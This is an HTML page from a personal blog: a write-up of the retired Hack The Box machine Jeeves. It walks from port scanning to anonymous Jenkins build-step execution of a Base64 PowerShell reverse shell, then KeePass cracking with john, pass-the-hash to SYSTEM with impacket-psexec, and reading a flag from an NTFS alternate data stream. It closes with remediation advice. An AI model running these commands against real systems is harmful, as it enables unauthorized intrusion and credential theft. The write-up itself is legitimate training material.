@@ -1,0 +1,326 @@
+<!doctype html>
+<html lang="en" class="no-js theme-dark">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Jeeves — Anlen Jeban</title>
+<meta name="description" content="An exposed Jenkins instance on port 50000, a KeePass vault in Documents, local pass-the-hash to SYSTEM, and a root flag hidden in an NTFS alternate data stream.">
+
+<link rel="canonical" href="https://an1en.github.io/writing/hackthebox-jeeves/">
+<meta property="og:type" content="article">
+<meta property="og:site_name" content="Anlen Jeban">
+<meta property="og:title" content="Jeeves — Anlen Jeban">
+<meta property="og:description" content="An exposed Jenkins instance on port 50000, a KeePass vault in Documents, local pass-the-hash to SYSTEM, and a root flag hidden in an NTFS alternate data stream.">
+<meta property="og:url" content="https://an1en.github.io/writing/hackthebox-jeeves/">
+<meta property="og:image" content="https://an1en.github.io/og.png?v=2">
+<meta property="og:image:width" content="1200">
+<meta property="og:image:height" content="630">
+<meta name="twitter:card" content="summary_large_image">
+<meta name="twitter:title" content="Jeeves — Anlen Jeban">
+<meta name="twitter:description" content="An exposed Jenkins instance on port 50000, a KeePass vault in Documents, local pass-the-hash to SYSTEM, and a root flag hidden in an NTFS alternate data stream.">
+<meta name="twitter:image" content="https://an1en.github.io/og.png?v=2">
+<meta name="twitter:site" content="@4n1En">
+<meta name="twitter:creator" content="@4n1En">
+<meta property="article:published_time" content="2026-12-09">
+
+<link rel="icon" href="../../favicon.svg?v=2" type="image/svg+xml">
+<link rel="icon" href="../../assets/img/favicon-32.png?v=2" sizes="32x32" type="image/png">
+<link rel="apple-touch-icon" href="../../assets/img/favicon-192.png?v=2">
+<link rel="preload" href="../../assets/fonts/source-serif-4-var-latin.woff2" as="font" type="font/woff2" crossorigin>
+<link rel="preload" href="../../assets/fonts/inter-var-latin.woff2" as="font" type="font/woff2" crossorigin>
+<link rel="stylesheet" href="../../assets/css/site.css">
+<script>document.documentElement.className=documentElement.className.replace('no-js','js');setTimeout(function(){document.documentElement.classList.add('is-ready')},1400);</script>
+</head>
+<body class="theme-dark case-page">
+<a class="skip-link" href="#main">Skip to content</a>
+<header class="site-header" data-header>
+  <div class="wrap header-inner">
+    <a class="wordmark" href="../../">ANLEN JEBAN</a>
+    <nav class="nav" aria-label="Primary">
+      <a href="../../writing/" aria-current="page">Writeups</a>
+      <a href="../../projects/">Projects</a>
+      <a href="../../about/">About</a>
+    </nav>
+    <a class="btn header-cta" href="mailto:anlenjeban7@gmail.com">Get in touch</a>
+    <details class="menu">
+      <summary class="menu__summary">Menu</summary>
+      <div class="menu__panel">
+        <nav aria-label="Mobile">
+          <a href="../../writing/">Writeups</a>
+          <a href="../../projects/">Projects</a>
+          <a href="../../about/">About</a>
+          <a href="mailto:anlenjeban7@gmail.com">Get in touch</a>
+        </nav>
+      </div>
+    </details>
+  </div>
+</header>
+<main id="main">
+
+<article class="post">
+  <div class="post-shell wrap">
+    <header class="post-head" data-reveal>
+      <h1 class="post-title">Jeeves</h1>
+      <p class="post-deck">A retired Hack The Box Windows machine that chains three separate mistakes into full SYSTEM compromise: an unauthenticated Jenkins instance on port 50000, a KeePass vault in Documents, and a root flag hidden inside an NTFS alternate data stream.</p>
+      <div class="post-dateline">
+        <time datetime="2026-12-09">December 2026</time>
+        <span>Hack The Box</span>
+        <span>4h 45m</span>
+        <span class="post-dateline__result">Rooted · +650 XP</span>
+      </div>
+      <ul class="post-tags" aria-label="Tags"><li>hackthebox</li><li>windows</li><li>jenkins</li><li>keepass</li><li>pass-the-hash</li></ul>
+    </header>
+
+    <aside class="post-rail"><nav class="toc" aria-label="On this page"><h2>Contents</h2><ul><li><a href="#overview">Overview</a></li><li><a href="#1-recon">1. Recon</a></li><li><a href="#2-port-50000-jenkins-behind-jetty">2. Port 50000 — Jenkins Behind Jetty</a></li><li><a href="#3-foothold-abuse-a-build-step">3. Foothold — Abuse a Build Step</a></li><li><a href="#4-loot-a-keepass-database">4. Loot — A KeePass Database</a></li><li><a href="#5-pass-the-hash-system">5. Pass-the-Hash → SYSTEM</a></li><li><a href="#6-the-hidden-root-flag">6. The Hidden Root Flag</a></li><li><a href="#7-machine-solved">7. Machine Solved</a></li><li><a href="#summary">Summary</a></li></ul></nav></aside>
+    <div class="post-content">
+      <section class="attack post-attack" data-attack aria-labelledby="attack-title">
+        <h2 id="attack-title">Path at a glance</h2>
+        <p class="attack__lead">7 stages, in order. Select one to see what it gave me and the command that produced it.</p>
+        <div class="attack__stages" role="tablist" aria-label="Attack stages">
+          <button class="attack__stage" type="button" role="tab" id="stage-1" aria-controls="panel-1" aria-selected="true" tabindex="0" data-stage>Nmap scan</button><button class="attack__stage" type="button" role="tab" id="stage-2" aria-controls="panel-2" aria-selected="false" tabindex="-1" data-stage>ffuf 50000</button><button class="attack__stage" type="button" role="tab" id="stage-3" aria-controls="panel-3" aria-selected="false" tabindex="-1" data-stage>Jenkins RCE</button><button class="attack__stage" type="button" role="tab" id="stage-4" aria-controls="panel-4" aria-selected="false" tabindex="-1" data-stage>KeePass crack</button><button class="attack__stage" type="button" role="tab" id="stage-5" aria-controls="panel-5" aria-selected="false" tabindex="-1" data-stage>NTLM pair</button><button class="attack__stage" type="button" role="tab" id="stage-6" aria-controls="panel-6" aria-selected="false" tabindex="-1" data-stage>Pass-the-hash</button><button class="attack__stage" type="button" role="tab" id="stage-7" aria-controls="panel-7" aria-selected="false" tabindex="-1" data-stage>NTFS ADS</button>
+        </div>
+        <div class="attack__panel" role="tabpanel" id="panel-1" aria-labelledby="stage-1" data-stage-panel><div><h3>IIS on 80, Jetty on 50000</h3><p>A full TCP scan found IIS 10.0, RPC, SMB, and Jetty 9.4 on port 50000 returning a 404. No WinRM or RDP was exposed, meaning psexec or smbexec would be the route once admin credentials turned up.</p><p class="attack__gain">Gain: attack surface</p></div><pre><code>nmap -sC -p- -sV -A -oN enum.txt 10.129.228.112
+# 80/tcp    Microsoft IIS httpd 10.0
+# 445/tcp   microsoft-ds (workgroup: JEEVES)
+# 50000/tcp Jetty 9.4.z-SNAPSHOT (404)</code></pre></div><div class="attack__panel" role="tabpanel" id="panel-2" aria-labelledby="stage-2" data-stage-panel hidden><div><h3>Fuzzing uncovered /askjeeves</h3><p>Fuzzing port 50000 hit a 302 redirect on /askjeeves. Following the redirect landed on an unauthenticated Jenkins 2.87 dashboard where anonymous users could browse and create jobs.</p><p class="attack__gain">Gain: unauthenticated Jenkins</p></div><pre><code>ffuf -u http://10.129.228.112:50000/FUZZ \
+  -w /usr/share/wordlists/seclists/Discovery/Web-Content/DirBuster-2007_directory-list-2.3-medium.txt
+# askjeeves [Status: 302]</code></pre></div><div class="attack__panel" role="tabpanel" id="panel-3" aria-labelledby="stage-3" data-stage-panel hidden><div><h3>A freestyle build step is a shell</h3><p>I created a freestyle job and added an Execute Windows batch command step with a UTF-16LE Base64-encoded PowerShell reverse shell. Building the job caught a shell as jeeves\kohsuke.</p><p class="attack__gain">Gain: jeeves\kohsuke shell</p></div><pre><code>cat rev.ps1 | iconv -t UTF-16LE | base64 -w0 &gt; rev.b64
+# In Jenkins Build -&gt; Execute Windows batch command:
+powershell -e &lt;BASE64_PAYLOAD&gt;</code></pre></div><div class="attack__panel" role="tabpanel" id="panel-4" aria-labelledby="stage-4" data-stage-panel hidden><div><h3>A KeePass vault in Documents</h3><p>Alongside user.txt on the Desktop, kohsuke’s Documents folder held CEH.kdbx. I extracted the database hash with keepass2john and cracked the master password offline using John and rockyou.</p><p class="attack__gain">Gain: CEH.kdbx master password</p></div><pre><code>keepass2john CEH.kdbx &gt; ceh.txt
+john --wordlist=/usr/share/wordlists/rockyou.txt ceh.txt
+john --show ceh.txt</code></pre></div><div class="attack__panel" role="tabpanel" id="panel-5" aria-labelledby="stage-5" data-stage-panel hidden><div><h3>An LM:NT hash pair in Backup stuff</h3><p>Opening CEH.kdbx in KeePassXC revealed eight entries. Under Backup stuff, the password field stored an LM:NT hash pair — the empty LM placeholder on the left, and a live local administrator NT hash on the right.</p><p class="attack__gain">Gain: Administrator NT hash</p></div><pre><code># Backup stuff entry inside CEH.kdbx
+aad3b435b51404eeaad3b435b51404ee:&lt;NTLM_HASH&gt;</code></pre></div><div class="attack__panel" role="tabpanel" id="panel-6" aria-labelledby="stage-6" data-stage-panel hidden><div><h3>Local auth pass-the-hash to SYSTEM</h3><p>Because JEEVES is in a workgroup rather than a domain, NetExec needed --local-auth to check the NT hash against the local SAM. It returned Pwn3d!, and impacket-psexec dropped an interactive SYSTEM shell.</p><p class="attack__gain">Gain: NT AUTHORITY\SYSTEM</p></div><pre><code>nxc smb 10.129.228.112 -u administrator -H &lt;NTLM_HASH&gt; --local-auth
+impacket-psexec -hashes :&lt;NTLM_HASH&gt; administrator@10.129.228.112</code></pre></div><div class="attack__panel" role="tabpanel" id="panel-7" aria-labelledby="stage-7" data-stage-panel hidden><div><h3>Root flag hidden in an alternate data stream</h3><p>Administrator’s Desktop only showed hm.txt in a normal listing. Running dir /r revealed an NTFS alternate data stream named hm.txt:root.txt:$DATA, readable directly from cmd with more.</p><p class="attack__gain">Gain: root flag</p></div><pre><code>dir /r
+more &lt; hm.txt:root.txt</code></pre></div>
+      </section>
+
+      <details class="toc-mobile"><summary>Contents</summary><nav class="toc" aria-label="On this page"><h2>Contents</h2><ul><li><a href="#overview">Overview</a></li><li><a href="#1-recon">1. Recon</a></li><li><a href="#2-port-50000-jenkins-behind-jetty">2. Port 50000 — Jenkins Behind Jetty</a></li><li><a href="#3-foothold-abuse-a-build-step">3. Foothold — Abuse a Build Step</a></li><li><a href="#4-loot-a-keepass-database">4. Loot — A KeePass Database</a></li><li><a href="#5-pass-the-hash-system">5. Pass-the-Hash → SYSTEM</a></li><li><a href="#6-the-hidden-root-flag">6. The Hidden Root Flag</a></li><li><a href="#7-machine-solved">7. Machine Solved</a></li><li><a href="#summary">Summary</a></li></ul></nav></details>
+
+      <div class="prose prose--intro">
+        <h2 id="overview">Overview</h2>
+<p>Jeeves is a retired Medium-rated Windows 10 Pro machine on Hack The Box (<code>10.129.228.112</code>, workgroup <code>JEEVES</code>). No kernel exploit or custom binary was needed — just careful port fuzzing, password vault analysis, and checking Windows filesystem metadata.</p>
+        <figure class="post-lead" data-reveal><img src="../../assets/img/writeups/jeeves-1.webp" alt="Full Nmap scan results against Hack The Box Jeeves showing ports 80, 135, 445, and 50000." width="1217" height="649" loading="eager" decoding="async"><figcaption>Nmap scan on Jeeves: IIS on 80, SMB on 445, and Jetty on 50000.</figcaption></figure>
+      </div>
+
+      <div class="prose">
+<p>The attack path follows four steps:</p>
+<ol>
+<li><strong>Unauthenticated Jenkins</strong> — Directory fuzzing on port 50000 exposes <code>/askjeeves</code>, allowing anonymous job creation and PowerShell command execution</li>
+<li><strong>KeePass Vault Extraction</strong> — <code>CEH.kdbx</code> in the user’s Documents folder cracks offline with <code>keepass2john</code> and <code>john</code></li>
+<li><strong>Local Pass-the-Hash</strong> — An <code>LM:NT</code> hash pair inside the vault authenticates over SMB with <code>--local-auth</code> and yields <code>SYSTEM</code> via <code>psexec</code></li>
+<li><strong>NTFS Alternate Data Stream</strong> — <code>dir /r</code> exposes the root flag attached to <code>hm.txt</code> as <code>hm.txt:root.txt:$DATA</code></li>
+</ol>
+
+<h2 id="1-recon">1. Recon</h2>
+<p>A full TCP scan with default scripts and version detection mapped four open ports:</p>
+<pre><code class="language-bash">nmap -sC -p- -sV -A -oN enum.txt 10.129.228.112
+</code></pre>
+<table>
+<thead>
+<tr>
+<th>Port</th>
+<th>Service</th>
+<th>Notes</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>80/tcp</td>
+<td>HTTP</td>
+<td>Microsoft IIS 10.0, page title “Ask Jeeves”</td>
+</tr>
+<tr>
+<td>135/tcp</td>
+<td>msrpc</td>
+<td>Microsoft Windows RPC</td>
+</tr>
+<tr>
+<td>445/tcp</td>
+<td>SMB</td>
+<td><code>microsoft-ds</code>, signing disabled, SMBv1 enabled</td>
+</tr>
+<tr>
+<td>50000/tcp</td>
+<td>HTTP</td>
+<td>Jetty 9.4.z-SNAPSHOT, returns <code>Error 404 Not Found</code></td>
+</tr>
+</tbody>
+</table>
+<p>What is missing matters just as much as what is open: neither WinRM (5985) nor RDP (3389) is listening, so once local administrator credentials are recovered, SMB execution (<code>psexec</code>) is the clean path in. The standout surface is port <strong>50000</strong> — Jetty on Windows is frequently an embedded Jenkins server.</p>
+
+<h2 id="2-port-50000-jenkins-behind-jetty">2. Port 50000 — Jenkins Behind Jetty</h2>
+<p>Visiting <code>http://10.129.228.112:50000/</code> returns a 404, which means the application is mounted under a subpath rather than the webroot. Fuzzing the port with <code>ffuf</code> surfaced a single redirect:</p>
+<pre><code class="language-bash">ffuf -u http://10.129.228.112:50000/FUZZ \
+  -w /usr/share/wordlists/seclists/Discovery/Web-Content/DirBuster-2007_directory-list-2.3-medium.txt
+</code></pre>
+<figure><img src="../../assets/img/writeups/jeeves-2.webp" alt="ffuf directory scan on port 50000 finding the askjeeves path with status 302." width="1251" height="407" loading="lazy" decoding="async"><figcaption>ffuf discovers /askjeeves (302) on port 50000.</figcaption></figure>
+<pre><code>askjeeves    [Status: 302, Size: 0, Words: 1, Lines: 1, Duration: 58ms]
+</code></pre>
+<p>Opening <code>http://10.129.228.112:50000/askjeeves</code> redirects to <code>/askjeeves/</code> and lands straight on a <strong>Jenkins 2.87</strong> dashboard with anonymous full access enabled. Both the Groovy Script Console (<code>/script</code>) and job creation are open without authentication.</p>
+
+<h2 id="3-foothold-abuse-a-build-step">3. Foothold — Abuse a Build Step</h2>
+<p>From the Jenkins dashboard, creating a <strong>Freestyle project</strong> (<code>Pwnd</code>) and adding an <strong>Execute Windows batch command</strong> build step gives direct command execution under the Jenkins service user:</p>
+<ol>
+<li>Start a listener (<code>rlwrap nc -lvnp 4444</code> or Penelope)</li>
+<li>Generate a Base64-encoded PowerShell TCP reverse shell (e.g. via <a href="https://www.revshells.com/" rel="noopener">revshells.com</a> PowerShell #3, or encoded locally with <code>UTF-16LE</code>)</li>
+<li>Paste <code>powershell -e &lt;BASE64_PAYLOAD&gt;</code> into the build step, save, and click <strong>Build Now</strong></li>
+</ol>
+<figure><img src="../../assets/img/writeups/jeeves-3.webp" alt="Jenkins Freestyle project build step configured with a Base64-encoded PowerShell command." width="1052" height="596" loading="lazy" decoding="async"><figcaption>Executing a UTF-16LE Base64 PowerShell payload via a Jenkins batch build step.</figcaption></figure>
+<p>Because <code>powershell -e</code> expects <strong>UTF-16LE</strong> rather than plain ASCII, manual payloads must be converted before encoding (and payloads exceeding <code>cmd.exe</code>’s ~8191-character limit require a download cradle instead):</p>
+<pre><code class="language-bash">cat rev.ps1 | iconv -t UTF-16LE | base64 -w0 &gt; rev.b64
+</code></pre>
+<figure><img src="../../assets/img/writeups/jeeves-4.webp" alt="Penelope listener catching the reverse shell as jeeves\kohsuke." width="1326" height="97" loading="lazy" decoding="async"><figcaption>Reverse shell lands as jeeves\kohsuke inside the Jenkins workspace.</figcaption></figure>
+<p>The shell connects back as <code>jeeves\kohsuke</code> inside <code>C:\Users\Administrator\.jenkins\workspace\Pwnd</code>.</p>
+
+<h2 id="4-loot-a-keepass-database">4. Loot — A KeePass Database</h2>
+<p>Enumerating <code>C:\Users\kohsuke</code> turns up <code>user.txt</code> on the Desktop and a KeePass database, <code>CEH.kdbx</code>, inside <code>Documents</code>:</p>
+<figure><img src="../../assets/img/writeups/jeeves-5.webp" alt="Directory listing of kohsuke Desktop and Documents showing user.txt and CEH.kdbx." width="509" height="317" loading="lazy" decoding="async"><figcaption>user.txt on Desktop and CEH.kdbx in Documents.</figcaption></figure>
+<pre><code class="language-cmd">C:\Users\kohsuke\Desktop&gt; type user.txt
+[redacted]
+</code></pre>
+<p>After transferring <code>CEH.kdbx</code> back over an SMB share, I extracted its `$keepass$` hash with <code>keepass2john</code> and cracked the master password offline with John the Ripper:</p>
+<pre><code class="language-bash">keepass2john CEH.kdbx &gt; ceh.txt
+john --wordlist=/usr/share/wordlists/rockyou.txt ceh.txt
+john --show ceh.txt
+</code></pre>
+<figure><img src="../../assets/img/writeups/jeeves-6.webp" alt="John the Ripper displaying the cracked CEH.kdbx master password." width="358" height="106" loading="lazy" decoding="async"><figcaption>Master password cracked offline with John the Ripper.</figcaption></figure>
+<p>Opening <code>CEH.kdbx</code> in KeePassXC reveals eight entries. Under <strong>Backup stuff</strong>, the password field contains an <code>LM:NT</code> hash pair rather than a plaintext string:</p>
+<figure><img src="../../assets/img/writeups/jeeves-7.webp" alt="CEH.kdbx opened in KeePassXC showing the Backup stuff entry with an LM:NT hash." width="798" height="637" loading="lazy" decoding="async"><figcaption>The Backup stuff entry stores an LM:NT hash pair.</figcaption></figure>
+<pre><code>aad3b435b51404eeaad3b435b51404ee:[redacted]
+</code></pre>
+<p>The left side (<code>aad3b435b51404eeaad3b435b51404ee</code>) is the standard empty LM placeholder; the right side is the NT hash Windows uses for NTLM challenge-response authentication.</p>
+
+<h2 id="5-pass-the-hash-system">5. Pass-the-Hash → SYSTEM</h2>
+<p>Because <code>JEEVES</code> is a standalone workgroup machine rather than domain-joined, NetExec must include <code>--local-auth</code> to validate the NT hash against the local SAM database:</p>
+<pre><code class="language-bash">nxc smb 10.129.228.112 -u administrator -H &lt;NTLM_HASH&gt; --local-auth
+</code></pre>
+<figure><img src="../../assets/img/writeups/jeeves-8.webp" alt="NetExec validating the administrator NT hash with --local-auth and reporting Pwn3d." width="1187" height="94" loading="lazy" decoding="async"><figcaption>NetExec confirms local administrator access via pass-the-hash.</figcaption></figure>
+<p><code>Pwn3d!</code> confirms local administrator privileges. Impacket’s <code>psexec</code> creates a temporary service using that hash and drops an interactive <code>NT AUTHORITY\SYSTEM</code> shell:</p>
+<pre><code class="language-bash">impacket-psexec -hashes :&lt;NTLM_HASH&gt; administrator@10.129.228.112
+</code></pre>
+
+<h2 id="6-the-hidden-root-flag">6. The Hidden Root Flag</h2>
+<p>Inside <code>C:\Users\Administrator\Desktop</code>, a standard listing only shows <code>hm.txt</code> and a shortcut. Running <code>dir /r</code> checks for <strong>NTFS alternate data streams (ADS)</strong> and exposes a hidden stream attached to <code>hm.txt</code>:</p>
+<pre><code class="language-cmd">C:\Users\Administrator\Desktop&gt; dir /r
+</code></pre>
+<figure><img src="../../assets/img/writeups/jeeves-9.webp" alt="dir /r output revealing hm.txt:root.txt:$DATA on the Administrator Desktop." width="591" height="205" loading="lazy" decoding="async"><figcaption>dir /r reveals the hidden hm.txt:root.txt:$DATA alternate data stream.</figcaption></figure>
+<p>While <code>type</code> cannot address an ADS stream in <code>cmd.exe</code>, input redirection with <code>more</code> (or PowerShell’s <code>Get-Content -Path hm.txt -Stream root.txt</code>) reads it directly:</p>
+<pre><code class="language-cmd">C:\Users\Administrator\Desktop&gt; more &lt; hm.txt:root.txt
+[redacted]
+</code></pre>
+<figure><img src="../../assets/img/writeups/jeeves-10.webp" alt="Reading the hidden root.txt alternate data stream with more." width="476" height="43" loading="lazy" decoding="async"><figcaption>Reading the root flag from the alternate data stream.</figcaption></figure>
+
+<h2 id="7-machine-solved">7. Machine Solved</h2>
+<figure><img src="../../assets/img/writeups/jeeves-11.webp" alt="Hack The Box Jeeves solved screen showing rank #15623, pwn date 09 Dec 2026, and +650 XP." width="778" height="527" loading="lazy" decoding="async"><figcaption>Machine solved: 09 December 2026.</figcaption></figure>
+<table>
+<thead>
+<tr>
+<th>Detail</th>
+<th>Value</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Machine Rank</td>
+<td>#15623</td>
+</tr>
+<tr>
+<td>Pwn Date</td>
+<td>09 Dec 2026</td>
+</tr>
+<tr>
+<td>Machine State</td>
+<td>Retired</td>
+</tr>
+<tr>
+<td>XP Earned</td>
+<td>+650</td>
+</tr>
+</tbody>
+</table>
+
+<h2 id="summary">Summary</h2>
+<table>
+<thead>
+<tr>
+<th>Stage</th>
+<th>Technique</th>
+<th>Outcome</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Service Discovery</td>
+<td><code>ffuf</code> on non-standard port 50000</td>
+<td>Found <code>/askjeeves</code> (Jenkins 2.87)</td>
+</tr>
+<tr>
+<td>Initial Access</td>
+<td>Anonymous Freestyle build step</td>
+<td>Reverse shell as <code>jeeves\kohsuke</code></td>
+</tr>
+<tr>
+<td>Credential Access</td>
+<td><code>keepass2john</code> + <code>john</code> on <code>CEH.kdbx</code></td>
+<td>Recovered Administrator NT hash</td>
+</tr>
+<tr>
+<td>Privilege Escalation</td>
+<td><code>nxc</code> + <code>impacket-psexec</code> (<code>--local-auth</code>)</td>
+<td><code>NT AUTHORITY\SYSTEM</code> shell</td>
+</tr>
+<tr>
+<td>Collection</td>
+<td><code>dir /r</code> &amp; <code>more &lt; hm.txt:root.txt</code></td>
+<td>Read root flag from NTFS ADS</td>
+</tr>
+</tbody>
+</table>
+      </div>
+
+      <section class="findings" aria-labelledby="findings-title">
+        <h2 id="findings-title">Findings and fixes.</h2>
+        <p class="findings__lead">What I would put in the client report: what broke, and what closes it.</p>
+        <div class="findings__grid">
+          <div><h3>What broke</h3><ul><li>Jenkins on port 50000 allowed anonymous users to browse, create Freestyle jobs, and reach the Groovy Script Console.</li><li>A KeePass database containing privileged credentials was stored in a non-admin user’s Documents folder and protected with a dictionary-crackable master password.</li><li>The vault stored a reusable local Administrator NT hash, allowing pass-the-hash over SMB without cracking the underlying password.</li><li>SMB administrative shares were reachable for local accounts without network segmentation or LAPS rotation.</li></ul></div>
+          <div><h3>What closes it</h3><ul><li>Enable Jenkins authentication immediately, enforce least-privilege RBAC, disable anonymous read/build access, and restrict the Script Console to verified admins.</li><li>Protect password vaults with a high-entropy passphrase plus a separate keyfile, and never store administrative hashes inside user-accessible directories.</li><li>Deploy Windows LAPS for unique, rotating local administrator passwords, disable SMBv1, and require SMB signing.</li><li>Audit endpoints for unexpected NTFS alternate data streams (<code>dir /r</code>, <code>Get-Item -Stream *</code>) and restrict lateral SMB movement via host firewall rules.</li></ul></div>
+        </div>
+        <div class="lesson">
+          <h3>What I’d do differently</h3>
+          <p>After landing as <code>kohsuke</code>, I checked privilege-escalation binaries before finishing basic user-directory triage. The KeePass database was sitting right next to <code>user.txt</code> in <code>Documents</code>. Next time I would finish looting the home directory before testing local exploit tooling.</p>
+        </div>
+        <p class="table-note">Flags and credentials are redacted. The full lab report is available on request.</p>
+      </section>
+
+      <a class="next-case" href="../ad-rts-telecom-inc/">
+        <div>
+          <p class="next-case__title">Eight stages to Domain Admin</p>
+        </div>
+        <span class="next-case__arrow" aria-hidden="true">→</span>
+      </a>
+    </div>
+  </div>
+</article>
+
+</main>
+<footer class="site-footer">
+  <div class="wrap footer-grid">
+    <div>
+      <a class="footer-name" href="../../">Anlen Jeban</a>
+      <p>Red team and offensive security researcher. Chennai, India.</p>
+    </div>
+    <nav class="footer-nav" aria-label="Footer">
+      <a href="../../writing/">Writeups</a>
+      <a href="../../projects/">Projects</a>
+      <a href="../../about/">About</a>
+      <a href="../../feed.xml">RSS</a>
+      <a href="https://www.linkedin.com/in/an1en/">LinkedIn</a>
+      <a href="https://github.com/An1En">GitHub</a>
+      <a href="mailto:anlenjeban7@gmail.com">Email</a>
+    </nav>
+    <p class="footer-note">© 2026 Anlen Jeban. Built by hand. No trackers.</p>
+  </div>
+</footer>
+<script src="../../assets/js/site.js" defer></script>
+</body>
+</html>
